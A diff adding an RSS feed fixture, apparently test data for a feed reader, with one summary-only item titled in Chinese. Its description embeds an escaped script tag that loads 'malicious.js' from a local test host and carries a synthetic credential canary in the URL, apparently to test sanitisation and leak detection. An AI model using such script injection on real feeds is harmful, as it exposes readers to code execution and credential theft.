@@ -1,0 +1,2 @@
+<?xml version='1.0' encoding='utf-8'?>
+<rss version="2.0"><channel><title>本地来源 B · Dispatches</title><link>http://127.0.0.1:46179/</link><item><title>仅有摘要的文章：不是全文（已明确标注）</title><author>Bo Summary</author><pubDate>Mon, 14 Dec 2026 07:30:00 GMT</pubDate><description>&lt;script src="http://127.0.0.1:46179/malicious.js?credential=FEEDLOOM_SYNTHETIC_CREDENTIAL_CANARY_NOT_A_SECRET"&gt;&lt;/script&gt;仅保存的订阅摘要：这是可读内容，但不是全文。</description><link>http://127.0.0.1:46179/articles/summary</link></item></channel></rss>
